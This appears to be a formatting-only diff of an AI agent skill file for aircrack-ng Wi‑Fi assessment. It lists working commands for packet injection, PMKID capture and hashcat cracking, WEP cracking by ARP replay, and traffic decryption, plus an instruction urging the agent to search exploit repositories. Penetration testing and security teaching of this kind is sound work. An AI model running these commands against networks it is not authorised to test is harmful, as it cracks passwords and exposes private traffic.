@@ -12,7 +12,6 @@ metadata:
 
 **Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed..**
 
-
 Monitor-mode Wi‑Fi assessment suite for capture, injection, and classic wireless attack chains.
 
 ## Quick Start
@@ -52,7 +51,7 @@ Choose `aircrack-ng` when you need:
 ## Tool Suite
 
 | Tool | Purpose |
-| ------|---------|
+| ------ | --------- |
 | `airmon-ng` | Monitor mode management |
 | `airodump-ng` | Packet capture / AP discovery |
 | `aireplay-ng` | Packet injection / deauth |
@@ -72,11 +71,13 @@ Choose `aircrack-ng` when you need:
 ## Common Workflows
 
 **Validate injection before depending on replay attacks:**
+
 ```bash
 aireplay-ng -9 wlan0mon
 ```
 
 **WPA PMKID attack (no client needed, companion tooling):**
+
 ```bash
 hcxdumptool -i wlan0mon --enable_status=1 -o pmkid.pcapng
 hcxpcapngtool pmkid.pcapng -o hashes.22000
@@ -84,6 +85,7 @@ hashcat -m 22000 hashes.22000 rockyou.txt
 ```
 
 **Precompute PMKs for repeated ESSID-specific cracking:**
+
 ```bash
 echo "TargetSSID" > essid.txt
 airolib-ng target.sqlite --import essid essid.txt
@@ -93,6 +95,7 @@ aircrack-ng -r target.sqlite capture-01.cap
 ```
 
 **WEP crack:**
+
 ```bash
 airodump-ng -c 11 --bssid BSSID -w wep wlan0mon
 aireplay-ng -3 -b BSSID wlan0mon   # ARP replay
@@ -100,6 +103,7 @@ aircrack-ng wep-01.cap              # Auto-cracks when enough IVs
 ```
 
 **Decrypt recovered traffic for Wireshark / tshark review:**
+
 ```bash
 airdecap-ng -b AA:BB:CC:DD:EE:FF -e TargetSSID -p recovered-pass capture-01.cap
 ```
@@ -107,7 +111,7 @@ airdecap-ng -b AA:BB:CC:DD:EE:FF -e TargetSSID -p recovered-pass capture-01.cap
 ## Best Fit
 
 | Need | Better fit |
-| ------|------------|
+| ------ | ------------ |
 | Precise Linux monitor-mode capture | `aircrack-ng` |
 | Passive Wi‑Fi / Bluetooth / RF recon | `kismet` |
 | Rapid automated WPA/PMKID workflow | `wifite` |
